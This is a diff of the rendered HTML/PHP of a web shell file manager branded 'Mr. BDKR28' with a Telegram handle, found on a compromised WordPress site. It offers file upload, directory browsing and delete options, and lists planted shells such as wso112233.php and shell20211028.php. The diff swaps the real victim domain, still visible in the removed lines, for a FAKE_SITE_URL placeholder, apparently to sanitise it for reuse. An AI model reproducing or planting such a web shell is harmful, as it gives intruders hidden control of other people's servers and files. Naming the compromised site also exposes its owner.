@@ -12,7 +12,7 @@ MielPops!
 <h1><center>Mr. BDKR28</center></h1>
 <h2><center>Tg: @MrBDKR28 </center></h2>
 <table width=700 border=0 cellpadding=3 cellspacing=1 align=center>
-<tbody><tr><td>We are in : <a href="<?php echo htmlspecialchars($_SERVER['PHP_SELF']); ?>?path=/">/</a><a href="<?php echo htmlspecialchars($_SERVER['PHP_SELF']); ?>?path=/sites">sites</a>/<a href="<?php echo htmlspecialchars($_SERVER['PHP_SELF']); ?>?path=/sites/abeille-potdemiel.fr">abeille-potdemiel.fr</a>/<a href="<?php echo htmlspecialchars($_SERVER['PHP_SELF']); ?>?path=/sites/abeille-potdemiel.fr/www">www</a>/<a href="<?php echo htmlspecialchars($_SERVER['PHP_SELF']); ?>?path=/sites/abeille-potdemiel.fr/www/api">api</a>/<a href="<?php echo htmlspecialchars($_SERVER['PHP_SELF']); ?>?path=/sites/abeille-potdemiel.fr/www/api/v1">v1</a>/<a href="<?php echo htmlspecialchars($_SERVER['PHP_SELF']); ?>?path=/sites/abeille-potdemiel.fr/www/api/v1/config">config</a>/<a href="<?php echo htmlspecialchars($_SERVER['PHP_SELF']); ?>?path=/sites/abeille-potdemiel.fr/www/api/v1/config/wp">wp</a>/<tr><td><form enctype=multipart/form-data method=GET>
+<tbody><tr><td>We are in : <a href="<?php echo htmlspecialchars($_SERVER['PHP_SELF']); ?>?path=/">/</a><a href="<?php echo htmlspecialchars($_SERVER['PHP_SELF']); ?>?path=/sites">sites</a>/<a href="<?php echo htmlspecialchars($_SERVER['PHP_SELF']); ?>?path=/sites/<?php echo FAKE_SITE_URL; ?>"><?php echo FAKE_SITE_URL; ?></a>/<a href="<?php echo htmlspecialchars($_SERVER['PHP_SELF']); ?>?path=/sites/<?php echo FAKE_SITE_URL; ?>/www">www</a>/<a href="<?php echo htmlspecialchars($_SERVER['PHP_SELF']); ?>?path=/sites/<?php echo FAKE_SITE_URL; ?>/www/api">api</a>/<a href="<?php echo htmlspecialchars($_SERVER['PHP_SELF']); ?>?path=/sites/<?php echo FAKE_SITE_URL; ?>/www/api/v1">v1</a>/<a href="<?php echo htmlspecialchars($_SERVER['PHP_SELF']); ?>?path=/sites/<?php echo FAKE_SITE_URL; ?>/www/api/v1/config">config</a>/<a href="<?php echo htmlspecialchars($_SERVER['PHP_SELF']); ?>?path=/sites/<?php echo FAKE_SITE_URL; ?>/www/api/v1/config/wp">wp</a>/<tr><td><form enctype=multipart/form-data method=GET>
 Upload File : <input type=file name=file value>
 <input type=submit value=upload>
 </form>
@@ -23,10 +23,10 @@ Upload File : <input type=file name=file value>
 <td><center>Permissions</center></td>
 <td><center>Options</center></td>
 <tr>
-<td><a href="<?php echo htmlspecialchars($_SERVER['PHP_SELF']); ?>?path=/sites/abeille-potdemiel.fr/www/api/v1/config/wp/wp-admin">wp-admin</a></td>
+<td><a href="<?php echo htmlspecialchars($_SERVER['PHP_SELF']); ?>?path=/sites/<?php echo FAKE_SITE_URL; ?>/www/api/v1/config/wp/wp-admin">wp-admin</a></td>
 <td><center>--</center></td>
 <td><center><font color=green>drwxr-xr-x</font></center></td>
-<td><center><form method=GET action="?option&amp;path=/sites/abeille-potdemiel.fr/www/api/v1/config/wp">
+<td><center><form method=GET action="?option&amp;path=/sites/<?php echo FAKE_SITE_URL; ?>/www/api/v1/config/wp">
 <select name=opt>
 <option value selected></option>
 <option value=delete>Delete</option>
@@ -36,10 +36,10 @@ Upload File : <input type=file name=file value>
 <input type=submit value=">">
 </form></center></td>
 <tr>
-<td><a href="<?php echo htmlspecialchars($_SERVER['PHP_SELF']); ?>?path=/sites/abeille-potdemiel.fr/www/api/v1/config/wp/wp-content">wp-content</a></td>
+<td><a href="<?php echo htmlspecialchars($_SERVER['PHP_SELF']); ?>?path=/sites/<?php echo FAKE_SITE_URL; ?>/www/api/v1/config/wp/wp-content">wp-content</a></td>
 <td><center>--</center></td>
 <td><center><font color=green>drwxr-xr-x</font></center></td>
-<td><center><form method=GET action="?option&amp;path=/sites/abeille-potdemiel.fr/www/api/v1/config/wp">
+<td><center><form method=GET action="?option&amp;path=/sites/<?php echo FAKE_SITE_URL; ?>/www/api/v1/config/wp">
 <select name=opt>
 <option value selected></option>
 <option value=delete>Delete</option>
@@ -49,10 +49,10 @@ Upload File : <input type=file name=file value>
 <input type=submit value=">">
 </form></center></td>
 <tr>
-<td><a href="<?php echo htmlspecialchars($_SERVER['PHP_SELF']); ?>?path=/sites/abeille-potdemiel.fr/www/api/v1/config/wp/wp-includes">wp-includes</a></td>
+<td><a href="<?php echo htmlspecialchars($_SERVER['PHP_SELF']); ?>?path=/sites/<?php echo FAKE_SITE_URL; ?>/www/api/v1/config/wp/wp-includes">wp-includes</a></td>
 <td><center>--</center></td>
 <td><center><font color=green>drwxr-xr-x</font></center></td>
-<td><center><form method=GET action="?option&amp;path=/sites/abeille-potdemiel.fr/www/api/v1/config/wp">
+<td><center><form method=GET action="?option&amp;path=/sites/<?php echo FAKE_SITE_URL; ?>/www/api/v1/config/wp">
 <select name=opt>
 <option value selected></option>
 <option value=delete>Delete</option>
@@ -62,10 +62,10 @@ Upload File : <input type=file name=file value>
 <input type=submit value=">">
 </form></center></td>
 <tr class=first><td><td><td><td><tr>
-<td><a href="<?php echo htmlspecialchars($_SERVER['PHP_SELF']); ?>?filesrc=/sites/abeille-potdemiel.fr/www/api/v1/config/wp/BDKR28.php&amp;path=/sites/abeille-potdemiel.fr/www/api/v1/config/wp">BDKR28.php</a></td>
+<td><a href="<?php echo htmlspecialchars($_SERVER['PHP_SELF']); ?>?filesrc=/sites/<?php echo FAKE_SITE_URL; ?>/www/api/v1/config/wp/BDKR28.php&amp;path=/sites/<?php echo FAKE_SITE_URL; ?>/www/api/v1/config/wp">BDKR28.php</a></td>
 <td><center>7.653 KB</center></td>
 <td><center><font color=green>-rw-r--r--</font></center></td>
-<td><center><form method=GET action="?option&amp;path=/sites/abeille-potdemiel.fr/www/api/v1/config/wp">
+<td><center><form method=GET action="?option&amp;path=/sites/<?php echo FAKE_SITE_URL; ?>/www/api/v1/config/wp">
 <select name=opt>
 <option value selected></option>
 <option value=delete>Delete</option>
@@ -76,10 +76,10 @@ Upload File : <input type=file name=file value>
 <input type=submit value=">">
 </form></center></td>
 <tr>
-<td><a href="<?php echo htmlspecialchars($_SERVER['PHP_SELF']); ?>?filesrc=/sites/abeille-potdemiel.fr/www/api/v1/config/wp/XX.php&amp;path=/sites/abeille-potdemiel.fr/www/api/v1/config/wp">XX.php</a></td>
+<td><a href="<?php echo htmlspecialchars($_SERVER['PHP_SELF']); ?>?filesrc=/sites/<?php echo FAKE_SITE_URL; ?>/www/api/v1/config/wp/XX.php&amp;path=/sites/<?php echo FAKE_SITE_URL; ?>/www/api/v1/config/wp">XX.php</a></td>
 <td><center>146.313 KB</center></td>
 <td><center><font color=green>-rw-r--r--</font></center></td>
-<td><center><form method=GET action="?option&amp;path=/sites/abeille-potdemiel.fr/www/api/v1/config/wp">
+<td><center><form method=GET action="?option&amp;path=/sites/<?php echo FAKE_SITE_URL; ?>/www/api/v1/config/wp">
 <select name=opt>
 <option value selected></option>
 <option value=delete>Delete</option>
@@ -90,10 +90,10 @@ Upload File : <input type=file name=file value>
 <input type=submit value=">">
 </form></center></td>
 <tr>
-<td><a href="<?php echo htmlspecialchars($_SERVER['PHP_SELF']); ?>?filesrc=/sites/abeille-potdemiel.fr/www/api/v1/config/wp/XX.php%27&amp;path=/sites/abeille-potdemiel.fr/www/api/v1/config/wp">XX.php'</a></td>
+<td><a href="<?php echo htmlspecialchars($_SERVER['PHP_SELF']); ?>?filesrc=/sites/<?php echo FAKE_SITE_URL; ?>/www/api/v1/config/wp/XX.php%27&amp;path=/sites/<?php echo FAKE_SITE_URL; ?>/www/api/v1/config/wp">XX.php'</a></td>
 <td><center>146.313 KB</center></td>
 <td><center><font color=green>-rw-r--r--</font></center></td>
-<td><center><form method=GET action="?option&amp;path=/sites/abeille-potdemiel.fr/www/api/v1/config/wp">
+<td><center><form method=GET action="?option&amp;path=/sites/<?php echo FAKE_SITE_URL; ?>/www/api/v1/config/wp">
 <select name=opt>
 <option value selected></option>
 <option value=delete>Delete</option>
@@ -104,10 +104,10 @@ Upload File : <input type=file name=file value>
 <input type=submit value=">">
 </form></center></td>
 <tr>
-<td><a href="<?php echo htmlspecialchars($_SERVER['PHP_SELF']); ?>?filesrc=/sites/abeille-potdemiel.fr/www/api/v1/config/wp/XX.php%27aze&amp;path=/sites/abeille-potdemiel.fr/www/api/v1/config/wp">XX.php'aze</a></td>
+<td><a href="<?php echo htmlspecialchars($_SERVER['PHP_SELF']); ?>?filesrc=/sites/<?php echo FAKE_SITE_URL; ?>/www/api/v1/config/wp/XX.php%27aze&amp;path=/sites/<?php echo FAKE_SITE_URL; ?>/www/api/v1/config/wp">XX.php'aze</a></td>
 <td><center>146.313 KB</center></td>
 <td><center><font color=green>-rw-r--r--</font></center></td>
-<td><center><form method=GET action="?option&amp;path=/sites/abeille-potdemiel.fr/www/api/v1/config/wp">
+<td><center><form method=GET action="?option&amp;path=/sites/<?php echo FAKE_SITE_URL; ?>/www/api/v1/config/wp">
 <select name=opt>
 <option value selected></option>
 <option value=delete>Delete</option>
@@ -118,10 +118,10 @@ Upload File : <input type=file name=file value>
 <input type=submit value=">">
 </form></center></td>
 <tr>
-<td><a href="<?php echo htmlspecialchars($_SERVER['PHP_SELF']); ?>?filesrc=/sites/abeille-potdemiel.fr/www/api/v1/config/wp/marijuana.php&amp;path=/sites/abeille-potdemiel.fr/www/api/v1/config/wp">marijuana.php</a></td>
+<td><a href="<?php echo htmlspecialchars($_SERVER['PHP_SELF']); ?>?filesrc=/sites/<?php echo FAKE_SITE_URL; ?>/www/api/v1/config/wp/marijuana.php&amp;path=/sites/<?php echo FAKE_SITE_URL; ?>/www/api/v1/config/wp">marijuana.php</a></td>
 <td><center>14.82 KB</center></td>
 <td><center><font color=green>-rw-r--r--</font></center></td>
-<td><center><form method=GET action="?option&amp;path=/sites/abeille-potdemiel.fr/www/api/v1/config/wp">
+<td><center><form method=GET action="?option&amp;path=/sites/<?php echo FAKE_SITE_URL; ?>/www/api/v1/config/wp">
 <select name=opt>
 <option value selected></option>
 <option value=delete>Delete</option>
@@ -132,10 +132,10 @@ Upload File : <input type=file name=file value>
 <input type=submit value=">">
 </form></center></td>
 <tr>
-<td><a href="<?php echo htmlspecialchars($_SERVER['PHP_SELF']); ?>?filesrc=/sites/abeille-potdemiel.fr/www/api/v1/config/wp/shell20211028.php&amp;path=/sites/abeille-potdemiel.fr/www/api/v1/config/wp">shell20211028.php</a></td>
+<td><a href="<?php echo htmlspecialchars($_SERVER['PHP_SELF']); ?>?filesrc=/sites/<?php echo FAKE_SITE_URL; ?>/www/api/v1/config/wp/shell20211028.php&amp;path=/sites/<?php echo FAKE_SITE_URL; ?>/www/api/v1/config/wp">shell20211028.php</a></td>
 <td><center>60.805 KB</center></td>
 <td><center><font color=green>-rw-r--r--</font></center></td>
-<td><center><form method=GET action="?option&amp;path=/sites/abeille-potdemiel.fr/www/api/v1/config/wp">
+<td><center><form method=GET action="?option&amp;path=/sites/<?php echo FAKE_SITE_URL; ?>/www/api/v1/config/wp">
 <select name=opt>
 <option value selected></option>
 <option value=delete>Delete</option>
@@ -146,10 +146,10 @@ Upload File : <input type=file name=file value>
 <input type=submit value=">">
 </form></center></td>
 <tr>
-<td><a href="<?php echo htmlspecialchars($_SERVER['PHP_SELF']); ?>?filesrc=/sites/abeille-potdemiel.fr/www/api/v1/config/wp/wso112233.php&amp;path=/sites/abeille-potdemiel.fr/www/api/v1/config/wp">wso112233.php</a></td>
+<td><a href="<?php echo htmlspecialchars($_SERVER['PHP_SELF']); ?>?filesrc=/sites/<?php echo FAKE_SITE_URL; ?>/www/api/v1/config/wp/wso112233.php&amp;path=/sites/<?php echo FAKE_SITE_URL; ?>/www/api/v1/config/wp">wso112233.php</a></td>
 <td><center>111.602 KB</center></td>
 <td><center><font color=green>-rw-r--r--</font></center></td>
-<td><center><form method=GET action="?option&amp;path=/sites/abeille-potdemiel.fr/www/api/v1/config/wp">
+<td><center><form method=GET action="?option&amp;path=/sites/<?php echo FAKE_SITE_URL; ?>/www/api/v1/config/wp">
 <select name=opt>
 <option value selected></option>
 <option value=delete>Delete</option>
